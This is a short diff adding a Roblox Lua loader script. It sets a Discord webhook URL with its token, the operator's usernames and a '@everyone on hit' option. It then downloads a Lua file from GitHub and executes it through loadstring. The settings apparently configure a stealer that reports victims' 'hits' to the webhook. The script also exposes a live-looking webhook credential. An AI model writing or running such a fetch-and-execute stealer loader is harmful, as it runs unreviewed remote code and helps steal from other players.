@@ -1,0 +1,9 @@
+-- SETTINGS
+_G.POOR_WEBHOOK = "https://discord.com/api/webhooks/1500598355234001058/2e_htSPI3t5tp-ofSwnm3mIdbiIYilkMnl1P47nbx_as70ExyVxpj_EiYNn9OX0hZ2Bs" -- Input Ur webhook Here
+_G.MY_USERNAMES = {"hi_itsmeslay123", "X", "X"} -- YOUR own usernames
+_G.PING_POOR = true -- True/False To Ping @Everyone ON HIT
+
+-- Load Main
+task.spawn(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/Balsback7/Baddies/refs/heads/main/freemium.lua", true))()
+end)
